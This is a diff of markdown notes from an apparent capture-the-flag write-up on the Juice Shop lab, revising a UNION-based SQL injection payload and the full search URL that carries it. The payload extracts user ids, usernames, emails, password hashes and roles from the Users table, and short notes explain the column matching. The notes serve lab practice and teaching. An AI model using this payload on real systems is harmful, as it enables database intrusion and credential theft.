@@ -25,11 +25,11 @@
   - updatedAt
   - deletedAt
 - Use the same method as the DB schema challenge
-- Injection directly to the API (`/rest/products`): `')) UNION SELECT email, password, '3', '4', '5', '6', '7', '8', '9' FROM Users--`
+- Injection directly to the API (`/rest/products`): `')) UNION SELECT id, username, email, password, role, '6', '7', '8', '9' FROM Users--`
 - Need to have the same amount of columns
 - `')`closes the original query
 - `UNION SELECT` combines results from Users table
-- Url: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=')) UNION SELECT email, password, '3', '4', '5', '6', '7', '8', '9' FROM Users--`
+- Url: `https://ctf.juice.cyber.epitest.eu/rest/products/search?q=')) UNION SELECT id, username, email, password, role, '6', '7', '8', '9' FROM Users--`
 
 ### Flag
 - 
